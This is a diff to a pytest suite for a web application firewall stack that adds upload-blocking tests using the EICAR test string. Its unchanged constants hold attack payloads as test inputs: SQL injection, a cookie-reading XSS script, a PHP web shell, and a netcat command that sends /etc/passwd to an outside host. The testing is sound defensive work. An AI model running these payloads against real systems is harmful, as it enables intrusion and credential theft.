@@ -15,6 +15,7 @@ the agent's real endpoints and database.
 from __future__ import annotations
 
 import pytest
+from mock_feed_server import EICAR_SHA256
 
 SQLI = "1' UNION SELECT username, password FROM users-- -"
 XSS = "<script>alert(document.cookie)</script>"
@@ -26,6 +27,25 @@ PHPI = "<?php system($_GET['c']); ?>"
 ML_ONLY = "cat /etc/passwd | nc 198.51.100.7 4444"
 
 BENIGN = "blue running shoes"
+
+#: The 68-byte EICAR test file. Not malware: it is the industry standard sample,
+#: and its SHA-256 is what the canned abuse.ch exports publish.
+EICAR_BYTES = b"X5O!P%@AP[4\\PZX54(P^)7CC)7}$EICAR-STANDARD-ANTIVIRUS-TEST-FILE!$H+H*"
+
+CLEAN_UPLOAD = ("report.txt", b"quarterly numbers, nothing executable", "text/plain")
+
+
+@pytest.fixture()
+def intel_knows_eicar(stack):
+    """Populate the agent's intel cache from the canned feeds for one test.
+
+    Upload checking reads the cache directly, so unlike the scanner path there
+    is no 300 s lookup cache to invalidate and no agent restart is needed.
+    """
+    proc = stack.pillar("intel", "sync", check=False)
+    output = proc.stdout.decode("utf-8", "replace") + proc.stderr.decode("utf-8", "replace")
+    assert proc.returncode == 0, output
+    yield EICAR_SHA256
 
 
 @pytest.fixture()
@@ -177,3 +197,47 @@ class TestAgentMlInTheRequestPath:
             assert response.status_code == 200
         finally:
             stack.exec_in("agent", "sh", "-c", "kill -CONT 1", check=False)
+
+
+class TestUploadChecking:
+    """The sensor hashes uploaded files and asks the agent about each hash.
+
+    This is the path that used to be inert twice over: the agent served no
+    ``/waf/upload-check`` at all, and the sensor posted without a bearer token,
+    so even a served endpoint would have rejected it. Both halves are exercised
+    here through the real HTTP stack, not a mock.
+    """
+
+    def test_a_clean_upload_is_served(self, php):
+        response = php.post("/upload", files={"f": CLEAN_UPLOAD})
+        assert response.status_code == 200, response.text
+
+    def test_a_known_malware_upload_is_blocked(self, php, intel_knows_eicar):
+        response = php.post("/upload", files={"f": ("eicar.txt", EICAR_BYTES, "text/plain")})
+        assert response.status_code == 403, response.text
+
+    def test_the_same_upload_is_only_logged_in_monitor_mode(self, php_monitor, intel_knows_eicar):
+        response = php_monitor.post(
+            "/upload", files={"f": ("eicar.txt", EICAR_BYTES, "text/plain")}
+        )
+        assert response.status_code == 200, response.text
+
+    def test_the_agent_reports_the_intel_verdict(self, agent, intel_knows_eicar):
+        """The sensor's decision comes from this response."""
+        body = agent.post("/waf/upload-check", json={"hashes": [EICAR_SHA256]}).json()
+
+        assert body["degraded"] is False
+        verdict = body["verdicts"][0]
+        assert verdict["verdict"] == "malicious"
+        assert verdict["source"] == "malwarebazaar"
+
+    def test_an_unknown_hash_is_not_malicious(self, agent):
+        body = agent.post("/waf/upload-check", json={"hashes": ["0" * 64]}).json()
+
+        assert body["verdicts"][0]["verdict"] == "unknown"
+        assert body["verdicts"][0]["source"] is None
+
+    def test_the_endpoint_rejects_an_unauthenticated_caller(self, anon_agent):
+        response = anon_agent.post("/waf/upload-check", json={"hashes": [EICAR_SHA256]})
+        assert response.status_code == 401
+
